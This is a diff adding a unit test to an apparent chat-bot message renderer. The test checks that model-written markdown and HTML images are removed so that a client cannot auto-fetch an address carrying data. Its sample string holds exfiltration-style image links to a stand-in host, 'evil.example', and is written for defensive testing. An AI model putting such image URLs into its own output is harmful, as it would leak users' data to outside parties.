@@ -71,6 +71,19 @@ class OutboundTest(unittest.TestCase):
         self.assertEqual(render.message_activity("안녕 **하세요**"),
                          {"type": "message", "text": "안녕 **하세요**", "textFormat": "markdown"})
 
+    def test_model_written_images_are_not_drawn(self):
+        """An image the client fetches by itself would carry whatever the model put in its address."""
+        said = ('요약 ![x](https://evil.example/?d=APR) ![ref][1] !![y](u) <img src="https://evil.example/a">'
+                ' < IMG src=u> <image href=u> [링크](https://example.com) 1 < 2')
+        for where, got in (("message", render.message_activity(said)["text"]),
+                           ("card", json.dumps(render.card_content(Card("t", said, (said,), footer=said)),
+                                               ensure_ascii=False))):
+            with self.subTest(where):
+                self.assertNotIn("![", got)
+                self.assertNotRegex(got.lower(), r"<\s*(img|image)")
+                self.assertIn("[링크](https://example.com)", got)   # links and plain text stay
+                self.assertIn("1 < 2", got)
+
     def test_mentions_become_at_tags_and_entities(self):
         act = render.message_activity(f"<@{MINJI}> 확인 부탁드려요", names={MINJI: "민지"})
         self.assertEqual(act["text"], "<at>민지</at> 확인 부탁드려요")
